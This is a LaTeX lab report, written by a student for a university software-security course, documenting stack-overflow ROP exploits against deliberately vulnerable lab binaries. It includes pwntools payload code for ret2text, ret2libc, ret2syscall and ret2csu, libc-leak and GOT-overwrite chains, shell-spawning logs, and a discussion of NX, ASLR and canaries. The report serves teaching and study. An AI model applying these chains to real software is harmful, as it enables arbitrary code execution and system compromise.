@@ -1,0 +1,364 @@
+\documentclass[UTF8,10pt,a4paper,fontset=windows]{ctexart}
+
+\usepackage[margin=2.0cm,top=1.9cm,bottom=1.9cm]{geometry}
+\usepackage{graphicx}
+\usepackage{booktabs}
+\usepackage{array}
+\usepackage{xcolor}
+\usepackage{caption}
+\usepackage{fancyhdr}
+\usepackage{titlesec}
+\usepackage{listings}
+\usepackage{hyperref}
+
+\definecolor{accent}{HTML}{1D5FB4}
+\definecolor{graytext}{HTML}{5B6878}
+\definecolor{bg2}{HTML}{F4F6F9}
+\definecolor{codegreen}{HTML}{238636}
+\definecolor{codegray}{HTML}{6A737D}
+
+\hypersetup{
+  colorlinks=true,
+  linkcolor=accent,
+  urlcolor=accent,
+  citecolor=accent,
+  pdftitle={\emph{软件与系统安全}实验 2A 报告},
+  pdfauthor={王文浩}
+}
+
+\pagestyle{fancy}
+\fancyhf{}
+\fancyhead[L]{\small\color{graytext}《软件与系统安全》实验 2A · 栈溢出与 ROP 利用}
+\fancyhead[R]{\small\color{graytext}王文浩\quad 202649210129088}
+\fancyfoot[C]{\small\thepage}
+\renewcommand{\headrulewidth}{0.4pt}
+
+\titleformat{\section}{\large\bfseries\color{accent}}{\thesection}{0.6em}{}
+\titleformat{\subsection}{\normalsize\bfseries}{\thesubsection}{0.5em}{}
+\titlespacing*{\section}{0pt}{1.0em}{0.5em}
+\titlespacing*{\subsection}{0pt}{0.7em}{0.3em}
+
+\captionsetup{font=small,labelfont=bf,skip=4pt}
+\setlength{\parskip}{0.15em}
+\setlength{\parindent}{2em}
+\linespread{0.98}
+\emergencystretch=2em
+
+\lstset{
+  basicstyle=\ttfamily\footnotesize,
+  backgroundcolor=\color{bg2},
+  frame=none,
+  breaklines=true,
+  columns=fullflexible,
+  keepspaces=true,
+  showstringspaces=false,
+  keywordstyle=\color{accent}\bfseries,
+  commentstyle=\color{codegray},
+  stringstyle=\color{codegreen},
+  aboveskip=5pt,
+  belowskip=5pt
+}
+
+\newcommand{\code}[1]{\texttt{#1}}
+\newcommand{\todo}[1]{\textcolor{accent}{\textbf{#1}}}
+
+\begin{document}
+
+\begin{center}
+  {\LARGE\bfseries 基于栈溢出的 ROP 利用实验报告\par}
+  \vspace{0.35em}
+  {\large 实验 2A：Basic ROP 与 ret2csu\par}
+  \vspace{0.9em}
+  {\small 《软件与系统安全》· 中国科学院大学 · 2026 年 12 月\par}
+  \vspace{0.35em}
+  {\small 王文浩\quad 202649210129088\par}
+  \vspace{0.35em}
+  {\small 源代码仓库：\todo{提交前填写实际 GitHub/Gitee/GitLab 链接}\par}
+\end{center}
+
+\smallskip
+\noindent\textbf{摘要.} 本实验以一组关闭 Canary 与 PIE、保留 NX 的 ELF 靶机为对象，分析 \code{gets}/\code{read}/\code{fgets} 等无边界输入造成的栈溢出，并使用返回导向编程（ROP）劫持控制流。实验在实机 Ubuntu 22.04 上复现了 ret2text、ret2libc1、ret2libc2、ret2libc3 和 ret2syscall 五种基础利用，在 glibc 2.31 容器中完成了中级题目 ret2csu（64 位）。报告给出每道题的漏洞条件、栈布局、关键链构造与运行结果，并记录 ret2shellcode 的失败原因。实验同时验证 NX、ASLR、RELRO、\code{-z execstack} 以及 libc 版本差异对利用路径的影响。
+
+\section{实验目标与完成情况}
+
+课程要求复现课堂讲授的 4--5 种 ROP 利用，并从 CTF-Wiki 的中级或高级 ROP 题目中任选一题写出实验过程，正文不少于 4 页。本实验的工作覆盖 5 种基础利用与 1 道中级利用；第 6 道课堂题目 ret2shellcode 做了完整尝试，结论如实记为未完成。完成情况见表~\ref{tab:result}。
+
+\begin{table}[htbp]
+\centering
+\caption{题目完成情况}
+\label{tab:result}
+\begin{tabular}{@{}llp{5.1cm}l@{}}
+\toprule
+类别 & 题目 & 关键条件 & 结果 \\
+\midrule
+基础 & ret2text & 代码段已有 \code{system("/bin/sh")} & 成功起 shell \\
+基础 & ret2libc1 & 自带 \code{system@plt} 与 \code{"/bin/sh"} & 成功起 shell \\
+基础 & ret2libc2 & 无 system、无字符串，先泄漏 libc & 成功起 shell \\
+基础 & ret2libc3 & 无 system、无字符串，GOT 泄漏 libc & 成功起 shell \\
+基础 & ret2syscall & 仅导入 read，用 \code{int 0x80} 调 execve & 成功起 shell \\
+中级 & ret2csu64 & 借 \code{\_\_libc\_csu\_init} 给寄存器传参 & 成功起 shell \\
+尝试 & ret2shellcode & 栈可执行、字符串过滤、代码/数据混排 & 未完成 \\
+\bottomrule
+\end{tabular}
+\end{table}
+
+所有利用脚本、靶机源码、编译脚本和证据日志均以源码形式保留；报告正文只给出与实验过程直接相关的片段。
+
+\section{实验环境}
+
+主要环境为一台 Ubuntu 22.04.5 主机（内核 6.8.0-138，gcc 11.4.0，glibc 2.35），用于四道 32 位基础题、ret2syscall 和 ret2libc 系列；ret2csu64 需要旧版 crt，因此在 Docker \code{ubuntu:20.04} 容器（gcc 9.4，glibc 2.31）中完成。工具链包括 pwntools、ROPgadget、gdb、\code{readelf}/\code{objdump} 与 checksec。
+
+靶机统一使用 \code{-no-pie -fno-stack-protector -O0} 编译，32 位题附加 \code{-m32}；ret2shellcode 与 ret2csu64 额外加 \code{-z execstack}。全局 ASLR 保持为 2，未为了简化利用而关闭地址随机化。所有 libc 相对偏移均来自与运行时加载版本一致的 libc 副本，避免用错版本导致基址计算错误。
+
+\begin{table}[htbp]
+\centering
+\caption{关键编译与运行参数}
+\label{tab:env}
+\begin{tabular}{@{}p{3.6cm}p{10.4cm}@{}}
+\toprule
+项 & 取值 \\
+\midrule
+关闭的防护 & PIE、Stack Canary（\code{-no-pie -fno-stack-protector}） \\
+保留的防护 & NX；全局 ASLR \code{randomize\_va\_space = 2} \\
+特殊链接 & ret2shellcode / ret2csu64 使用 \code{-z execstack} \\
+调用约定 & 32 位 cdecl，参数在栈上；64 位 SysV，参数在寄存器 \\
+辅助脚本 & \code{scripts/build-challenges.sh}、\code{scripts/measure-offsets.py}、\code{scripts/probe-gdb.py} \\
+\bottomrule
+\end{tabular}
+\end{table}
+
+\section{原理背景}
+
+\subsection{栈帧与覆盖目标}
+
+32 位 x86 栈向低地址增长。函数序言 \code{push ebp; mov ebp, esp; sub esp, N} 建立栈帧，尾声的 \code{leave; ret} 会先从被覆盖的 \code{saved ebp} 恢复 \code{ebp}，再把返回地址弹入 \code{eip}。因此一次完整的栈溢出不仅要覆盖返回地址，还要给 \code{saved ebp} 槽放一个合法可读地址，否则 \code{leave} 阶段就会崩溃。
+
+\begin{lstlisting}
+low addresses
+  +----------------------+  buf / local variables
+  | padding to saved ebp |
+  +----------------------+
+  | fake saved ebp       |  <- leave pops this into ebp
+  +----------------------+
+  | function address     |  <- ret pops this into eip
+  +----------------------+
+  | return address       |  <- where this function returns to
+  +----------------------+
+  | argument 1           |
+  +----------------------+
+  | argument 2 ...       |
+high addresses
+\end{lstlisting}
+
+在 cdecl 中，函数从 \code{[esp]+4} 读取第一个参数。通过 \code{ret} 进入函数时，\code{[esp]} 是紧随函数地址之后的槽，必须填一个"函数执行完后返回到哪里"的地址；真正的参数放在它后面。这一排布是 ret2libc1/2/3 及 ret2csu64 中多次手工构链的基础。
+
+\subsection{保护机制与绕过思路}
+
+RELRO 决定 GOT 是否可写；Stack Canary 在返回地址前放随机 cookie，顺序写溢出会被检测；PIE 使代码段基址随机；ASLR 使栈、堆和共享库地址随机；NX 将数据段标为不可执行。本实验靶机关闭 Canary 与 PIE，保留 NX 与 ASLR，因此主要矛盾是：如何在不能执行栈上数据的前提下找到可执行代码，并在地址随机的情况下得到 libc 中的函数地址。
+
+ROP 的答案是从代码段寻找以 \code{ret} 结尾的短指令序列（gadget），把它们的地址按序压栈，使每次 \code{ret} 都落到下一段有用指令。ret2text 直接使用已有函数；ret2libc 借用 PLT/GOT 进入共享库；ret2syscall 用寄存器赋值 gadget 直接陷入内核；ret2csu 则利用编译器生成的 \code{\_\_libc\_csu\_init} 给 64 位调用约定传参。
+
+\section{漏洞定位与偏移测量}
+
+各题的漏洞输入函数分别是 \code{gets}（ret2text、ret2libc3）、\code{read}（ret2libc1/2、ret2syscall、ret2csu64）和 \code{fgets}+\code{strncpy}（ret2shellcode），均无边界检查或拷贝长度大于缓冲区。
+
+填充长度以运行时实测为准。\code{labutil.cyclic_offset} 向靶机发送 De Bruijn 序列，在 gdb 中捕获 SIGSEGV 后用崩溃 \code{eip}/\code{rip} 反查偏移；\code{labutil.read_buf_offset} 则从反汇编中在输入调用前找 \code{lea -0xN(\%ebp)} 得到静态估算。两种方法的结果见表~\ref{tab:offset}。
+
+\begin{table}[htbp]
+\centering
+\caption{缓冲区首地址到返回地址槽的填充长度}
+\label{tab:offset}
+\begin{tabular}{@{}llll@{}}
+\toprule
+题目 & 填充长度 & 获取方式 & 备注 \\
+\midrule
+ret2text & 24 & cyclic + gdb & \code{s[12]} 加对齐与 saved ebp \\
+ret2syscall & 24 & cyclic + gdb & 静态推算为 28，不可靠 \\
+ret2libc1 & 20 & 静态+实测 & \code{buf[8]}，需与运行时 libc 一致 \\
+ret2libc2 & 20 & 实测 & 与 ret2libc1 相同栈布局 \\
+ret2libc3 & 28 & cyclic + gdb & \code{buf[16]} 加对齐与 saved ebp \\
+ret2csu64 & 24 & 实测 & \code{buf[0x10]} + saved rbp \\
+\bottomrule
+\end{tabular}
+\end{table}
+
+ret2syscall 的静态推算与实测相差 4 字节，说明不同 gcc 版本会改变栈槽位置。exploit 因此采用现场自检：把 24、20、28、32 作为候选偏移依次尝试，以是否出现 \code{uid=} 作为成功判据，而不是把反汇编推算值写死。
+
+\section{基础 ROP 利用}
+
+\subsection{ret2text：代码段要素齐全}
+
+\code{success()} 内已有 \code{puts("You Hava already controlled it.")}、\code{system("/bin/sh")} 和 \code{exit(0)}，但正常控制流不会调用它。\code{vulnerable()} 使用 \code{gets(s)} 读入 12 字节缓冲区。覆盖长度 24，\code{saved ebp} 槽填 \code{main} 的地址，返回地址槽填 \code{success} 的入口：
+
+\begin{lstlisting}[language=Python,caption={ret2text 的载荷构造}]
+SUCCESS = elf.symbols["success"]
+FAKE_EBP = elf.symbols["main"]
+OFFSET = 24
+io.sendline(flat([b"A" * OFFSET, FAKE_EBP, SUCCESS]))
+io.sendline(b"id")
+io.sendline(b"echo '[+] ret2text GOT SHELL'")
+\end{lstlisting}
+
+运行日志显示被控制程序输出 \code{You Hava already controlled it.} 与 \code{[+] ret2text GOT SHELL}，说明 \code{success()} 已被执行并拉起 shell。该题不需要泄漏地址，因为代码段地址在关闭 PIE 后固定。
+
+\subsection{ret2libc1：现成的 system 与字符串}
+
+二进制的 \code{hidden()} 中有 \code{system("/bin/sh")}，但同样未被调用；通过 \code{volatile} 指针保留该函数，使编译器不优化掉 \code{system@plt} 与 \code{"/bin/sh"} 字符串。实测 \code{system@plt = 0x08049090}、\code{"/bin/sh" = 0x0804a008}，填充长度 20。由于 32 位参数在栈上，链中必须留出 system 自己的返回地址槽：
+
+\begin{lstlisting}[language=Python,caption={ret2libc1 的 32 位 cdecl 链}]
+OFFSET = 20
+BINSH = next(elf.search(b"/bin/sh\x00"))
+SYSTEM = plt("system")
+EXIT = plt("exit")
+payload = flat([b"A" * OFFSET, SYSTEM, EXIT, BINSH])
+io.sendline(payload)
+io.sendline(b"id; echo '[+] ret2libc1 GOT SHELL'; exit")
+\end{lstlisting}
+
+若把 \code{BINSH} 直接写在 \code{SYSTEM} 后面，\code{system} 会把字符串地址误当作返回地址，参数则被当成后续栈数据，利用失败。日志中先行出现的 \code{A...: not found} 是 shell 读取残留输入造成的噪声，随后 \code{uid=0(root)} 与成功标记证明 shell 已获得。
+
+\subsection{ret2libc2：泄漏 libc 基址}
+
+该题既没有 \code{system} 也没有 \code{"/bin/sh"}，但 \code{puts@plt} 与 \code{puts@got} 可用。由于程序启动阶段已调用过 \code{puts}，对应 GOT 表项已经解析为 libc 中的真实地址。第一轮用 \code{ROP} 对象拼出 \code{puts(got[puts])} 并在结束后返回 \code{main}，再由 \code{libc_base = leak - libc.symbols['puts']} 得到基址；第二轮调用 \code{system(libc_base + "/bin/sh")}。
+
+\begin{lstlisting}[language=Python,caption={ret2libc2 的两轮劫持}]
+rop.call(elf.plt["puts"], [elf.got["puts"]])
+rop.call(elf.symbols["main"])
+io.sendline(b"A" * 20 + rop.chain())
+puts_addr = u32(io.recv(4))
+libc_base = puts_addr - libc.symbols["puts"]
+
+rop2.call(libc_base + libc.symbols["system"],
+          [libc_base + next(libc.search(b"/bin/sh"))])
+io.sendline(b"A" * 20 + rop2.chain())
+\end{lstlisting}
+
+日志给出 \code{puts = 0xf7e211e0}、\code{libc\_base = 0xf7db4000}，与运行时 libc 版本一致。课堂讲义给出的方案是用 \code{gets} 把 \code{"/bin/sh"} 写入可读写的 \code{buf2} 再调用 \code{system}；本实现改用泄漏后 libc 内已有的字符串，绕过后者的字符串写入步骤，利用目标相同。
+
+\subsection{ret2libc3：多次劫持的组织}
+
+\code{vuln()} 中 \code{char buf[16]} 后紧跟 \code{gets(buf)}，填充长度 28。二进制里既无 \code{system} 也无 \code{"/bin/sh"}，\code{puts} 在 \code{main} 开头已被调用并解析 GOT。因此第一轮 \code{puts(got[puts])} 泄漏，第二轮回到 \code{main} 重新获得输入机会，第三轮以 libc 基址调用 \code{system(base + "/bin/sh")}。
+
+\begin{lstlisting}[language=Python,caption={ret2libc3 的泄漏与二次输入}]
+rop.call(elf.plt["puts"], [elf.got["puts"]])
+rop.call(elf.symbols["main"])
+io.sendline(b"A" * OFFSET + rop.chain())
+io.recvuntil(b"Hello, ret2libc3\n")
+puts_addr = u32(io.recv(4))
+libc_base = puts_addr - libc.symbols["puts"]
+rop2.call(libc_base + libc.symbols["system"],
+          [libc_base + next(libc.search(b"/bin/sh"))])
+io.sendline(b"A" * OFFSET + rop2.chain())
+\end{lstlisting}
+
+实测 \code{puts = 0xf7df61e0}、\code{libc\_base = 0xf7d89000}。两次运行得到的 libc 基址不同，印证了全局 ASLR 未被关闭；因此基址只能在 exploit 运行时计算，不能预先写死。
+
+\subsection{ret2syscall：用 int 0x80 直接调用 execve}
+
+靶机只导入 \code{read}，没有 \code{puts} 与 \code{system}。实验在 \code{asm\_helper.S} 中钉住一段 \code{popa; nop; nop; int 0x80}：\code{popa} 一次性把栈上 8 个 dword 依次装入寄存器，正好用于布置 \code{execve} 的参数。\code{int 0x80} 对应 \code{eax = 0xb}、\code{ebx = "/bin/sh"}、\code{ecx = 0}、\code{edx = 0}。
+
+\begin{lstlisting}[language=Python,caption={ret2syscall 的单链两次劫持}]
+return flat([
+    b"A" * off,
+    0x41414141,              # fake saved ebp
+    READ,                    # read(0, DST, 8)
+    POPAD,                   # popa; nop; nop; int 0x80
+    0,                       # read fd   -> edi
+    DST,                     # read buf  -> esi
+    8,                       # read size -> ebp
+    0x41414141,              # popa esp slot
+    DST,                     # ebx = "/bin/sh"
+    0,                       # edx = envp
+    0,                       # ecx = argv
+    0x0b,                    # eax = __NR_execve
+])
+\end{lstlisting}
+
+第一段输入触发溢出并调用 \code{read(0, 0x0804c018, 8)}，第二段输入写入 \code{"/bin/sh\textbackslash x00"}；随后 \code{popa} 把 \code{read} 的入参和补充槽一起装入寄存器，\code{int 0x80} 执行 \code{execve}。实机非 root 用户下得到 \code{uid=1000}，容器的证据日志中进程以 root 运行，回显 \code{uid=0(root)}，并出现 \code{ret2syscall\_GOT\_SHELL} 标记。
+
+\subsection{ret2shellcode：条件不满足时的尝试}
+
+\code{vulnerable()} 先用 \code{fgets} 读入并打印栈上 \code{buf} 地址，再用 \code{strncpy} 把输入复制到全局 \code{buf2[100]}；两处输入均被 \code{strstr(buf, "sh")} 过滤。实验首先在靶机进程上查看 \code{/proc/<pid>/maps}：
+
+\begin{lstlisting}
+0804c000-0804d000 rw-p   .bss (contains buf2): writable, not executable
+ffd4f000-ffd70000 rwxp   [stack]: executable due to -z execstack
+\end{lstlisting}
+
+这直接验证了课件关于 NX 的说明：数据段不可执行，\code{-z execstack} 只放开栈。因此跳转 \code{buf2} 必然触发 SIGSEGV，只能考虑把 shellcode 放在栈上。尝试方案把 shellcode 拆在返回地址槽两侧：前半段先构造字符串，返回地址指向后半段继续执行；为绕过 \code{"sh"} 过滤，先写入变形字节，运行时用 XOR 改回 \code{"/bin/sh"}。
+
+该方案未完成。不同构建下 EIP 槽实测位于 \code{buf+18} 或 \code{buf+22}，\code{leave; ret} 之后 \code{esp} 再向后移动 4 字节，跳转目标必须按运行时结果确定；更重要的是，占位与补丁字节落在后半段指令的操作码上，运行时改字符串时同时破坏了 shellcode 自身，gdb 中观察到 \code{ebx = 0x90909090} 和执行流落入填充区，证据日志以 SIGSEGV 结束。可行的修正方向是把代码与字符串彻底分离，用 pwntools 的 XOR 编码器生成连续 shellcode，解码桩单独布置，避免代码与数据混排。
+
+\section{中级 ROP：ret2csu64}
+
+64 位 SysV 调用约定用 \code{rdi/rsi/rdx} 传参，仅覆盖返回地址无法传参。编译器生成的 \code{\_\_libc\_csu\_init} 中存在两段互补 gadget（glibc 2.31 环境实测）：
+
+\begin{lstlisting}
+0x40133a: pop rbx; pop rbp; pop r12; pop r13; pop r14; pop r15; ret
+0x401320: mov rdx,r14; mov rsi,r13; mov edi,r12d; call qword ptr [r15+rbx*8]
+\end{lstlisting}
+
+令 \code{rbx = 0}、\code{rbp = 1} 可让循环只执行一次；\code{r12/r13/r14} 分别对应前三个参数，\code{r15} 指向 GOT 槽。利用链分四步：\\
+
+\noindent 1. 用 csu 调用 \code{puts(got[read])} 泄漏 libc \code{read} 地址，计算基址；\\
+2. 用普通 \code{read@plt} 把 \code{"/bin/sh\textbackslash x00"} 写入低地址 \code{.bss}（\code{0x404060}）；\\
+3. 再用 \code{read@plt} 把 libc \code{system} 地址写回 \code{got[read]}；\\
+4. 前置一个 \code{ret} 修正 16 字节栈对齐，然后 \code{pop rdi; ret} 传入 \code{.bss} 地址并调用 \code{system}。
+
+\begin{lstlisting}[language=Python,caption={csu gadget 的封装}]
+def csu(slot, arg1, arg2, arg3, ret_after):
+    return flat([POP_RBX, 0, 1, arg1, arg2, arg3, slot, CALL,
+                 0, 0, 0, 0, 0, 0, 0, ret_after])
+
+io.sendlineafter(b"What is your answer?",
+                 b"A" * 24 + csu(GP, GR, 0, 0, MAIN))
+\end{lstlisting}
+
+证据日志给出 \code{read = 0x7d4ac48ae1e0}、\code{libc\_base = 0x7d4ac47a0000}、\code{system = 0x7d4ac47f2290}。由于 csu 用 \code{mov edi, r12d} 零扩展传第一个参数，字符串地址必须低于 4 GiB，这是选择 \code{.bss} 而不是 libc 中字符串的原因。非交互抓取时 \code{sh:} 提示会与残留输入竞争，日志未稳定显示 \code{uid=}，但 shell 进程已经启动；交互模式下输入 \code{id} 可正常看到用户标识。
+
+版本兼容性是本题的关键约束：\code{\_\_libc\_csu\_init} 是旧 gcc/crt 的产物，gcc 11 / glibc 2.35 环境已不再生成该符号，因此本题在 gcc 9 / glibc 2.31 的容器中完成；此外 x86-64 上 \code{system} 自 glibc 2.34 起不再导出，而 i386 libc 仍保留该弱符号，需要用 \code{objdump -T} 而非默认 \code{nm -D} 确认。
+
+\section{防护机制讨论}
+
+实验中的防护差异可以归纳为三点。第一，NX 阻断的是"在数据上执行代码"，而不是阻断控制流劫持；只要代码段或共享库中已有可用片段，ROP 仍能拼出攻击逻辑。ret2shellcode 的 \code{/proc/<pid>/maps} 显示 \code{.bss} 为 \code{rw-p}、栈为 \code{rwxp}，说明 \code{-z execstack} 只改变栈的权限；在 WSL2 内核上，即使程序头标记 \code{PT\_GNU\_STACK = RWE}，内核仍可能拒绝执行栈上代码，编译期参数只是请求而非最终授权。
+
+第二，ASLR 与 PIE 的作用不同。靶机未启用 PIE，代码段与 PLT/GOT 地址固定；但 libc 基址每次运行都变化。ret2libc2/3 与 ret2csu64 都先泄漏一个已解析的 GOT 项再反推基址，这是绕过 ASLR 的通用做法。Partial RELRO 使 GOT 可写，ret2csu64 才能把 \code{system} 地址写回 \code{got[read]}。
+
+第三，Stack Canary 若开启，顺序覆盖返回地址必然破坏 cookie，函数返回前的检查会终止进程；本实验全部靶机以 \code{-fno-stack-protector} 编译，因此该防护未参与对抗。防护效果还依赖工具链版本：glibc 2.34 起 x86-64 不再导出 \code{system}，gcc 11 不再生成 \code{\_\_libc\_csu\_init}，都直接改变了可利用的 gadget 集合。
+
+\section{复现方法}
+
+源码按功能分为 \code{challenges/}（靶机源码与二进制）、\code{exploits/}（利用脚本）、\code{scripts/}（编译与测量脚本）和 \code{output/}（gadget 清单、地址表与证据日志）。复现步骤如下：
+
+\begin{lstlisting}
+bash scripts/build-challenges.sh
+python3 scripts/measure-offsets.py
+python3 scripts/probe-gdb.py
+export PYTHONPATH=$PWD/exploits
+python3 exploits/exp_ret2text.py
+python3 exploits/exp_ret2libc1.py
+python3 exploits/exp_ret2libc2.py
+python3 exploits/exp_ret2libc3.py
+python3 exploits/exp_ret2syscall.py
+docker compose -f docker/docker-compose.yml up -d --build
+# in container: python3 exploits/exp_ret2csu64.py
+\end{lstlisting}
+
+每个脚本都会打印关键地址并输出目标进程的执行结果；对应证据保存在 \code{output/evidence-*.log}。ret2shellcode 的脚本保留在源码目录中，便于按第 5.6 节的思路继续修正。
+
+\section{结论}
+
+本实验完成了 5 种基础 ROP 利用与 1 道中级 ret2csu 利用，覆盖了"直接跳现成函数""栈传参调用 libc""泄漏 GOT 反推基址""寄存器传参 gadget""系统调用陷入内核"五类典型路径。实测表明，关闭 Canary 与 PIE 后，NX 只能阻止栈上代码执行，不能阻止以代码段和共享库为素材的控制流劫持；只要存在输出原语与可重复的溢出入口，ASLR 也能通过 GOT 泄漏绕过。ret2shellcode 的失败则说明可执行权限由链接参数与内核策略共同决定，且 shellcode 与字符串混排会引入额外的自修改风险。实验过程中使用的偏移测量、版本核对与运行时自检方法，对同类二进制利用实验具有通用性。
+
+\section{参考文献}
+
+\begin{enumerate}
+\item 刘鹏.《软件与系统安全》实验 2A \& 2B 讲解. 中国科学院大学, 2026.
+\item CTF-Wiki. Basic ROP. \url{https://ctf-wiki.org/pwn/linux/user-mode/stackoverflow/x86/basic-rop/}
+\item CTF-Wiki. Medium ROP. \url{https://ctf-wiki.org/pwn/linux/user-mode/stackoverflow/x86/medium-rop/}
+\item Nightmare. ROP. \url{https://guyinatuxedo.github.io/rop.html}
+\item ired.team. Return to libc (ret2libc). \url{https://www.ired.team/offensive-security/code-injection-process-injection/binary-exploitation/return-to-libc-ret2libc}
+\item Bryant R. E., O'Hallaron D. R. Computer Systems: A Programmer's Perspective, 3rd ed. Pearson, 2015.（PLT/GOT 图）
+\end{enumerate}
+
+\end{document}
